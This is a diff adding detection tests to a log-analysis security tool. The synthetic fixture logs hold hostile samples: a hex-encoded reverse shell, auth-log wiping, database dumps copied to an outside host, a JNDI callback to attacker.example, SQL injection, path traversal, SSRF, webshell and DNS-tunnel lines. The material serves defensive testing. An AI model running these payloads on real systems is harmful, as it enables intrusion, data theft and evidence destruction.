@@ -378,3 +378,267 @@ def test_dummy_correlation_and_masked_report(capsys):
     assert "grouped=" in out
 
 
+def test_auditd_join_hex_decode_and_command_rules():
+    text = "\n".join(
+        [
+            'node=app02 type=SYSCALL msg=audit(1797974900.000:48006): arch=c000003e syscall=59 success=yes exit=0 ppid=8968 pid=8975 auid=1010 uid=1010 gid=1010 euid=1010 tty=(none) comm="bash" exe="/usr/bin/bash" key="exec"',
+            'node=app02 type=EXECVE msg=audit(1797974900.000:48006): argc=3 a0="bash" a1="-c" a2=62617368202D69203E26202F6465762F7463702F3139382E35312E3130302E37372F3434343420303E2631',
+            'node=app02 type=SYSCALL msg=audit(1797975540.000:48009): arch=c000003e syscall=59 success=yes exit=0 ppid=11806 pid=11813 auid=1010 uid=0 gid=0 euid=0 tty=(none) comm="truncate" exe="/usr/bin/truncate" key="exec"',
+            'node=app02 type=EXECVE msg=audit(1797975540.000:48009): argc=4 a0="truncate" a1="-s" a2="0" a3="/var/log/auth.log"',
+            'node=db01 type=SYSCALL msg=audit(1798047840.000:48010): arch=c000003e syscall=59 success=yes exit=0 ppid=28288 pid=28295 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="mysqldump" exe="/usr/bin/mysqldump" key="exec"',
+            'node=db01 type=EXECVE msg=audit(1798047840.000:48010): argc=4 a0="mysqldump" a1="--all-databases" a2="-r" a3="/dev/shm/q4.sql"',
+        ]
+    )
+    result = analyze_text(text)
+    kinds = {a.kind for e in result.events for a in e.attacks}
+    assert "reverse_shell" in kinds
+    assert "log_tampering" in kinds
+    assert "exfiltration" in kinds
+    assert all(f.status == FindingStatus.ALERT for f in result.findings)
+
+
+def test_host_behaviour_rules():
+    lines = [
+        "Dec 23 03:01:10 app02 sudo: deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/vim -c :!/bin/sh",
+        "Dec 23 03:01:50 app02 useradd[26402]: new user: name=sysupd, UID=0, GID=0, home=/home/sysupd, shell=/bin/sh",
+        "Dec 23 03:05:01 app02 CRON[17505]: (root) CMD (/tmp/.cache-upd >/dev/null 2>&1)",
+        "Dec 23 03:09:20 app02 systemd[3901]: Stopped Security Auditing Service.",
+        "Dec 23 00:17:01 app02 CRON[27162]: (root) CMD (cd / && run-parts --report /etc/cron.hourly)",
+        "Dec 23 11:12:01 app02 useradd[16664]: new user: name=svc_monitoring, UID=1020, GID=1020, home=/home/svc_monitoring, shell=/bin/bash",
+    ]
+    result = analyze_text("\n".join(lines))
+    kinds = [{a.kind for a in e.attacks} for e in result.events]
+    assert "privilege_escalation" in kinds[0]
+    assert "uid0_account" in kinds[1]
+    assert "persistence" in kinds[2]
+    assert "defense_evasion" in kinds[3]
+    assert result.events[4].attacks == []
+    assert result.events[5].attacks == []
+
+
+def test_web_normalisation_and_passwd_path():
+    cases = [
+        (
+            '192.0.2.233 - - [23/Dec/2026:14:08:00 +0530] "GET /api/v2/orders?id=5/**/uNiOn/**/sElEcT/**/null,version()-- HTTP/1.1" 200 1 "-" "Mozilla/5.0"',
+            "sqli",
+        ),
+        (
+            '192.0.2.233 - - [23/Dec/2026:14:09:22 +0530] "GET /api/v2/orders?id=5%20AND%20SLEEP(5) HTTP/1.1" 200 1 "-" "Mozilla/5.0"',
+            "sqli",
+        ),
+        (
+            '192.0.2.233 - - [23/Dec/2026:14:15:00 +0530] "GET /api/v2/session HTTP/1.1" 401 1 "-" "${${lower:j}ndi:ldap://attacker.example/x}"',
+            "jndi",
+        ),
+        (
+            '203.0.113.31 - - [20/Dec/2026:12:19:09 +0530] "GET /download?file=..%2F..%2F..%2Fetc%2Fpasswd HTTP/1.1" 200 1 "-" "Mozilla/5.0"',
+            "traversal",
+        ),
+    ]
+    for line, kind in cases:
+        result = analyze_text(line)
+        assert kind in {a.kind for a in result.events[0].attacks}, line
+    benign = analyze_text(
+        '10.20.4.113 - - [23/Dec/2026:08:56:45 +0530] "GET /docs/etc/passwd-policy HTTP/1.1" 200 3500 "-" "Mozilla/5.0"'
+    )
+    assert benign.events[0].attacks == []
+
+
+def test_slow_brute_force_and_lateral_movement():
+    fails = [
+        f"Dec 23 {hour:02d}:{minute:02d}:00 db01 sshd[1]: Failed password for root from 198.51.100.140 port 33000 ssh2"
+        for hour, minute in (
+            (5, 10), (5, 33), (5, 56), (6, 19), (6, 42),
+            (7, 5), (7, 28), (7, 51), (8, 14), (8, 37),
+        )
+    ]
+    slow = analyze_text("\n".join(fails))
+    assert any(c.kind == "brute_force" and c.source_ip == "198.51.100.140" for c in slow.correlations)
+
+    lateral = "\n".join(
+        [
+            "Dec 23 02:41:00 bastion01 sshd[2346]: Failed password for rmehta from 203.0.113.201 port 41000 ssh2",
+            "Dec 23 02:41:47 bastion01 sshd[16846]: Failed password for akumar from 203.0.113.201 port 41001 ssh2",
+            "Dec 23 02:42:34 bastion01 sshd[20741]: Failed password for pnair from 203.0.113.201 port 41002 ssh2",
+            "Dec 23 02:43:21 bastion01 sshd[17163]: Failed password for deploy from 203.0.113.201 port 41003 ssh2",
+            "Dec 23 02:44:08 bastion01 sshd[6886]: Failed password for invalid user jsingh from 203.0.113.201 port 41004 ssh2",
+            "Dec 23 02:52:08 bastion01 sshd[3523]: Accepted password for deploy from 203.0.113.201 port 41990 ssh2",
+            "Dec 23 02:52:09 bastion01 sshd[3523]: pam_unix(sshd:session): session opened for user deploy(uid=1010) by (uid=0)",
+            "Dec 23 02:55:30 app02 sshd[19066]: Accepted password for deploy from 10.20.0.4 port 52811 ssh2",
+            "Dec 23 03:01:10 app02 sudo: deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/vim -c :!/bin/sh",
+        ]
+    )
+    moved = analyze_text(lateral)
+    kinds = {c.kind for c in moved.correlations}
+    assert "brute_force" in kinds
+    assert "lateral_movement" in kinds
+    lat = next(c for c in moved.correlations if c.kind == "lateral_movement")
+    assert "deploy" in lat.summary
+    assert "10.20.0.4" in lat.summary
+    vim = next(e for e in moved.events if "vim -c" in e.raw_text)
+    assert vim.event_id in lat.event_ids
+
+
+def test_failed_login_does_not_imply_openssh_enum_cve():
+    result = analyze_text(
+        "Dec 23 02:44:08 bastion01 sshd[6886]: Failed password for invalid user jsingh from 203.0.113.201 port 41004 ssh2"
+    )
+    ids = [c.cve_id for c in result.findings[0].candidate_cves]
+    assert "CVE-2018-15473" not in ids
+    versioned = analyze_text("OpenSSH_7.7 server listening")
+    assert "CVE-2018-15473" in [c.cve_id for c in versioned.findings[0].candidate_cves]
+
+
+def test_bearer_mask_and_routine_sudo_hidden(capsys):
+    from cyberlens.cli import main
+    from cyberlens.report import render_html
+
+    text = "\n".join(
+        [
+            "2026-12-23T16:22:09+05:30 app02 orderservice[2211]: DEBUG Authorization: Bearer DUMMYTOKEN.abc123.notreal",
+            "Dec 23 01:05:36 bastion01 sudo: pnair : TTY=pts/2 ; PWD=/home/pnair ; USER=root ; COMMAND=/usr/bin/systemctl status nginx",
+            "Dec 23 03:01:10 app02 sudo: deploy : TTY=pts/0 ; PWD=/tmp ; USER=root ; COMMAND=/usr/bin/vim -c :!/bin/sh",
+        ]
+    )
+    result = analyze_text(text)
+    html = render_html(result, "secrets")
+    assert "DUMMYTOKEN" not in html
+    assert "Authorization: Bearer ********" in html
+    assert "systemctl status nginx" not in html
+    assert "vim -c" in html
+
+    sample = Path(__file__).resolve().parent / "_tmp_cli.log"
+    # Use stdin-less temp file via analyze CLI on a written path in pytest tmp is easier:
+    # fall through to main with a local file created beside the test via capsys only.
+    import tempfile
+
+    with tempfile.NamedTemporaryFile("w", encoding="utf-8", delete=False) as fh:
+        fh.write(text)
+        path = fh.name
+    try:
+        rc = main(["analyze", path])
+        assert rc == 0
+        out = capsys.readouterr().out
+        assert "DUMMYTOKEN" not in out
+        assert "Bearer ********" in out
+        assert "systemctl status nginx" not in out
+        assert "vim -c" in out
+    finally:
+        Path(path).unlink(missing_ok=True)
+
+
+def test_service_account_shell_alerts_regardless_of_command():
+    www = "\n".join(
+        [
+            'node=edge01 type=SYSCALL msg=audit(1798062480.000:71007): arch=c000003e syscall=59 success=yes exit=0 ppid=9596 pid=9603 auid=4294967295 uid=33 gid=33 euid=33 tty=(none) comm="uname" exe="/usr/bin/uname" key="exec"',
+            'node=edge01 type=EXECVE msg=audit(1798062480.000:71007): argc=2 a0="uname" a1="-a"',
+            'node=edge01 type=SYSCALL msg=audit(1798062540.000:71008): arch=c000003e syscall=59 success=yes exit=0 ppid=12243 pid=12250 auid=4294967295 uid=33 gid=33 euid=33 tty=(none) comm="sh" exe="/usr/bin/sh" key="exec"',
+            'node=edge01 type=EXECVE msg=audit(1798062540.000:71008): argc=3 a0="sh" a1="-c" a2="echo hi"',
+        ]
+    )
+    result = analyze_text(www)
+    assert all("service_account_exec" in {a.kind for a in e.attacks} for e in result.events)
+    ci = analyze_text(
+        "\n".join(
+            [
+                'node=ci01 type=SYSCALL msg=audit(1798084200.000:71003): arch=c000003e syscall=59 success=yes exit=0 ppid=19026 pid=19033 auid=4294967295 uid=2010 gid=2010 euid=2010 tty=(none) comm="docker" exe="/usr/bin/docker" key="exec"',
+                'node=ci01 type=EXECVE msg=audit(1798084200.000:71003): argc=8 a0="docker" a1="run" a2="--rm" a3="-v" a4="/home/runner/build:/src" a5="node:22" a6="npm" a7="test"',
+            ]
+        )
+    )
+    assert all(e.attacks == [] for e in ci.events)
+
+
+def test_backup_transfer_is_not_exfiltration_but_external_dump_is():
+    backup = "\n".join(
+        [
+            'node=files01 type=SYSCALL msg=audit(1798054200.000:71001): arch=c000003e syscall=59 success=yes exit=0 ppid=30742 pid=30749 auid=4294967295 uid=0 gid=0 euid=0 tty=(none) comm="mysqldump" exe="/usr/bin/mysqldump" key="exec"',
+            'node=files01 type=EXECVE msg=audit(1798054200.000:71001): argc=4 a0="mysqldump" a1="inventory" a2="-r" a3="/backup/inventory.sql"',
+            'node=files01 type=SYSCALL msg=audit(1798054440.000:71002): arch=c000003e syscall=59 success=yes exit=0 ppid=8894 pid=8901 auid=4294967295 uid=0 gid=0 euid=0 tty=(none) comm="scp" exe="/usr/bin/scp" key="exec"',
+            'node=files01 type=EXECVE msg=audit(1798054440.000:71002): argc=3 a0="scp" a1="/backup/inventory.sql" a2="backup@10.40.0.50:/vault/"',
+        ]
+    )
+    quiet = analyze_text(backup)
+    assert all("exfiltration" not in {a.kind for a in e.attacks} for e in quiet.events)
+
+    hostile = "\n".join(
+        [
+            'node=db01 type=SYSCALL msg=audit(1798047840.000:48010): arch=c000003e syscall=59 success=yes exit=0 ppid=28288 pid=28295 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="mysqldump" exe="/usr/bin/mysqldump" key="exec"',
+            'node=db01 type=EXECVE msg=audit(1798047840.000:48010): argc=4 a0="mysqldump" a1="--all-databases" a2="-r" a3="/dev/shm/q4.sql"',
+            'node=db01 type=SYSCALL msg=audit(1798047940.000:48012): arch=c000003e syscall=59 success=yes exit=0 ppid=9284 pid=9291 auid=1003 uid=1003 gid=1003 euid=1003 tty=(none) comm="scp" exe="/usr/bin/scp" key="exec"',
+            'node=db01 type=EXECVE msg=audit(1798047940.000:48012): argc=3 a0="scp" a1="/dev/shm/q4.sql.gz" a2="x@203.0.113.66:/tmp/"',
+        ]
+    )
+    loud = analyze_text(hostile)
+    assert all("exfiltration" in {a.kind for a in e.attacks} for e in loud.events)
+
+
+def test_dns_tunnel_statistics():
+    benign = "\n".join(
+        f"Dec 24 00:{i:02d}:14 edge01 dnsmasq[611]: query[A] api.example.net from 10.40.5.204"
+        for i in range(0, 20, 2)
+    )
+    quiet = analyze_text(benign)
+    assert all(e.attacks == [] for e in quiet.events)
+    tunnel = "\n".join(
+        [
+            f"Dec 24 02:10:{i:02d} edge01 dnsmasq[611]: query[TXT] "
+            f"{'a1b2c3d4e5f6g7h8i9j0k' + f'{i:02d}'}xyzxyzxyzxyzxyzxyzxyz.t.exfil.example from 10.40.0.30"
+            for i in range(0, 48, 6)
+        ]
+    )
+    loud = analyze_text(tunnel)
+    assert any(c.kind == "dns_tunnel" for c in loud.correlations)
+    assert all("dns_tunnel" in {a.kind for a in e.attacks} for e in loud.events)
+
+
+def test_baseline_flags_external_login_after_internal_history():
+    lines = [
+        f"Dec 24 00:{i:02d}:19 edge01 sshd[15978]: Accepted publickey for ljoseph from 10.40.9.28 port 44253 ssh2: ED25519 SHA256:dummy2229"
+        for i in range(10, 20)
+    ]
+    lines.append(
+        "Dec 24 02:06:00 files01 sshd[25407]: Accepted publickey for vsharma from 198.51.100.201 port 50444 ssh2: ED25519 SHA256:dummy0000"
+    )
+    # Need history on the same host for the unusual login score.
+    lines = [
+        f"Dec 24 01:{i:02d}:00 files01 sshd[1]: Accepted publickey for vsharma from 10.40.9.12 port 55000 ssh2: ED25519 SHA256:dummy1044"
+        for i in range(10, 20)
+    ] + [lines[-1]]
+    result = analyze_text("\n".join(lines))
+    last = result.events[-1]
+    assert "unusual_login" in {a.kind for a in last.attacks}
+    assert all("unusual_login" not in {a.kind for a in e.attacks} for e in result.events[:-1])
+
+
+def test_sigma_web_rules_cover_ssti_ssrf_and_webshell():
+    cases = [
+        '203.0.113.150 - - [24/Dec/2026:03:12:00 +0530] "GET /render?tpl=%7B%7B7*7%7D%7D HTTP/1.1" 200 8117 "-" "Mozilla/5.0"',
+        '203.0.113.150 - - [24/Dec/2026:03:12:53 +0530] "GET /fetch?url=http://169.254.169.254/latest/meta-data/iam/ HTTP/1.1" 200 14276 "-" "Mozilla/5.0"',
+        '203.0.113.150 - - [24/Dec/2026:03:16:25 +0530] "GET /uploads/img_2041.php?c=uname+-a HTTP/1.1" 200 10958 "-" "Mozilla/5.0"',
+    ]
+    for line in cases:
+        result = analyze_text(line)
+        assert result.events[0].attacks, line
+        assert result.findings[0].status == FindingStatus.ALERT
+
+
+def test_linux_test3_context_dns_baseline_and_sigma():
+    sample = Path(__file__).resolve().parents[1] / "data" / "samples" / "linux_test3_logs.txt"
+    from cyberlens.pipeline import analyze_file
+
+    result = analyze_file(sample)
+    backup = [e for e in result.events if "mysqldump" in e.raw_text or "backup@10.40.0.50" in e.raw_text]
+    assert backup
+    assert all("exfiltration" not in {a.kind for a in e.attacks} for e in backup)
+    www = [e for e in result.events if "uid=33" in e.raw_text or 'a0="python3"' in e.raw_text or 'a0="sh"' in e.raw_text]
+    assert any("service_account_exec" in {a.kind for a in e.attacks} for e in www)
+    assert any(c.kind == "dns_tunnel" for c in result.correlations)
+    login = next(e for e in result.events if "198.51.100.201" in e.raw_text)
+    assert "unusual_login" in {a.kind for a in login.attacks}
+    ssti = next(e for e in result.events if "%7B%7B7*7%7D%7D" in e.raw_text)
+    assert ssti.attacks
+    docker_ci = next(e for e in result.events if 'a7="test"' in e.raw_text)
+    assert docker_ci.attacks == []
+
+
